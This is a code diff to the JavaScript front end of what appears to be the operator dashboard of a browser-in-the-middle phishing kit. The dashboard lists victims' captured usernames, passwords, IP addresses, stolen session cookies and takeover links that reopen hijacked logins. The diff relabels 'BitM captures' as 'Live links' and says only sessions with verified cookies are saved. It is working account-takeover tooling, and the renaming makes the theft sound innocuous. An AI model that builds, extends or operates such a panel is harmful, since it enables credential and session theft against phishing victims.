@@ -106,7 +106,7 @@ function renderChrome() {
     '<nav class="nav">' +
       '<div class="nav-group">Monitor</div>' +
       '<div class="nav-item' + (S.view === 'sessions' ? ' active' : '') + '" data-act="view" data-id="sessions">' + ico('sessions') + '<span>Sessions</span><span class="count">' + stats.total_sessions + '</span></div>' +
-      '<div class="nav-item' + (S.view === 'bitm' ? ' active' : '') + '" data-act="view" data-id="bitm">' + ico('link') + '<span>BitM captures</span><span class="count" id="bitmCount">' + (S.links ? S.links.length : 0) + '</span></div>' +
+      '<div class="nav-item' + (S.view === 'bitm' ? ' active' : '') + '" data-act="view" data-id="bitm">' + ico('link') + '<span>Live links</span><span class="count" id="bitmCount">' + (S.links ? S.links.length : 0) + '</span></div>' +
     '</nav>' +
     '<div class="side-foot">' +
       '<span><span class="dot" id="liveDot"></span> live</span>' +
@@ -114,8 +114,8 @@ function renderChrome() {
     '</div>';
 
   if (S.view === 'bitm') {
-    $('#pageTitle').textContent = 'BitM captures';
-    $('#pageDesc').textContent = (S.links ? S.links.length : 0) + ' saved capture links · kept separately from cookie history';
+    $('#pageTitle').textContent = 'Live links';
+    $('#pageDesc').textContent = (S.links ? S.links.length : 0) + ' saved live links · kept separately from cookie history';
     $('#topActions').innerHTML =
       '<button class="btn sm" data-act="theme" title="Toggle light/dark">' + ico('theme') + '</button>' +
       '<button class="btn sm" data-act="refresh">' + ico('refresh') + ' Refresh</button>' +
@@ -228,12 +228,12 @@ async function renderBitmLinksView() {
   var d = await API.get('/api/v1/bitm-links');
   S.links = d.links || [];
   var bc = document.getElementById('bitmCount'); if (bc) bc.textContent = S.links.length;
-  var pd = document.getElementById('pageDesc'); if (pd) pd.textContent = S.links.length + ' saved capture links · kept separately from cookie history';
+  var pd = document.getElementById('pageDesc'); if (pd) pd.textContent = S.links.length + ' saved live links · kept separately from cookie history';
   var h = '';
   if (!S.links.length) {
-    h = '<div class="card"><div class="empty"><div class="big">◇</div>No saved BitM capture links yet.<div class="hint mt8">BitM links appear here as soon as a BitM session starts. Clearing session history keeps these links and their browser profiles.</div></div></div>';
+    h = '<div class="card"><div class="empty"><div class="big">◇</div>No live links yet.<div class="hint mt8">Only BitM sessions with real cookies are saved here: verified logins and sessions kept for review. Pending or invalid sessions are not stored. Clearing session history keeps these live links and their browser profiles.</div></div></div>';
   } else {
-    h = '<div class="card pad0"><table><thead><tr><th>User</th><th>Provider / type</th><th>Status</th><th>Capture link</th><th>Updated</th><th></th></tr></thead><tbody>';
+    h = '<div class="card pad0"><table><thead><tr><th>User</th><th>Provider / type</th><th>Status</th><th>Live link</th><th>Updated</th><th></th></tr></thead><tbody>';
     S.links.forEach(function (l) {
       var userCell = l.username ? esc(l.username) : (l.lead_email ? esc(l.lead_email) : '<span class="dim">unknown user</span>');
       if (l.label) userCell = '<span class="badge mut" style="margin-right:6px">' + esc(l.label) + '</span>' + userCell;
@@ -261,8 +261,8 @@ async function renderBitmLinksView() {
     h += '</tbody></table></div>';
   }
   $('#content').innerHTML =
-    '<div class="card mb14" style="padding:14px 16px"><div class="hint" style="line-height:1.55">Saved BitM capture links are kept separately from session history and cookies. Clearing sessions in <b>Sessions</b> keeps these links and their saved browser profiles. Deleting a saved link closes its browser and removes its profile from this server.</div>' +
-    (S.links.length ? '<div class="actions mt10"><button class="btn sm danger" data-act="bitm-clear">Delete all saved links</button></div>' : '') +
+    '<div class="card mb14" style="padding:14px 16px"><div class="hint" style="line-height:1.55">Live links are saved separately from session history and cookies, and only when a BitM capture has real cookies with status <b>verified</b> or <b>needs review</b>. Clearing sessions in <b>Sessions</b> keeps these links and their saved browser profiles. Deleting a live link closes its browser and removes its profile from this server.</div>' +
+    (S.links.length ? '<div class="actions mt10"><button class="btn sm danger" data-act="bitm-clear">Delete all live links</button></div>' : '') +
     '</div>' + h;
 }
 function stageBadge(s) {
@@ -316,7 +316,7 @@ async function openSession(id) {
       row('Username', s.username || '-', s.username) + row('Password', s.password || '-', s.password) +
       row('Status', (s.stage_name || 'visited') + (s.usable ? '' : ' (not confirmed)')) +      row('IP', s.remote_addr || '-') + row('Location', geo) +
       row('Captured', fmtTime(s.create_time)) + row('Landing URL', s.landing_url || '-') +
-      (s.custom && s.custom.bitm_takeover_url ? row('BitM link', s.custom.bitm_takeover_url, s.custom.bitm_takeover_url) : '') +
+      (s.custom && s.custom.bitm_takeover_url ? row('Live link', s.custom.bitm_takeover_url, s.custom.bitm_takeover_url) : '') +
     '</div>' +
     (s.usable ? '' : '<div class="note warn mt8"><b>Not usable.</b> ' + esc(s.usable_reason || 'no cookie evidence') +
       (s.missing_cookies && s.missing_cookies.length ? '<div class="mt8 mono" style="font-size:11px">missing: ' + esc(s.missing_cookies.join(', ')) + '</div>' : '') +
@@ -441,24 +441,24 @@ var ACTIONS = {
   view: function (id) { S.view = id === 'bitm' ? 'bitm' : 'sessions'; closeDrawer(); render(); },
   'bitm-open': function (id, el) { window.open(el.getAttribute('data-copy'), '_blank'); },
   'bitm-del': function (id) {
-    if (!confirm('Delete this saved BitM capture link and its browser profile?\n\nThis does not affect other links or session history.')) return;
+    if (!confirm('Delete this live link and its browser profile?\n\nThis does not affect other links or session history.')) return;
     run(async function () {
       await API.del('/api/v1/bitm-links/' + encodeURIComponent(id));
-      toast('Capture link deleted', 'ok');
+      toast('Live link deleted', 'ok');
       render();
     });
   },
   'bitm-clear': function () {
-    if (!confirm('Delete ALL saved BitM capture links and their browser profiles?\n\nSession history is not affected.')) return;
+    if (!confirm('Delete ALL live links and their browser profiles?\n\nSession history is not affected.')) return;
     run(async function () {
       var r = await API.post('/api/v1/bitm-links/clear', {});
-      toast('Deleted ' + (r.deleted || 0) + ' saved link(s)', 'ok');
+      toast('Deleted ' + (r.deleted || 0) + ' live link(s)', 'ok');
       render();
     });
   },
   'bitm-rename': function (id) {
     var cur = (S.links || []).filter(function (l) { return l.token === id; })[0];
-    var label = prompt('Label for this capture link (for example the recipient email or note):', cur ? (cur.label || '') : '');
+    var label = prompt('Label for this live link (for example the recipient email or note):', cur ? (cur.label || '') : '');
     if (label === null) return;
     run(async function () {
       await API.post('/api/v1/bitm-links/' + encodeURIComponent(id) + '/label', { label: label });
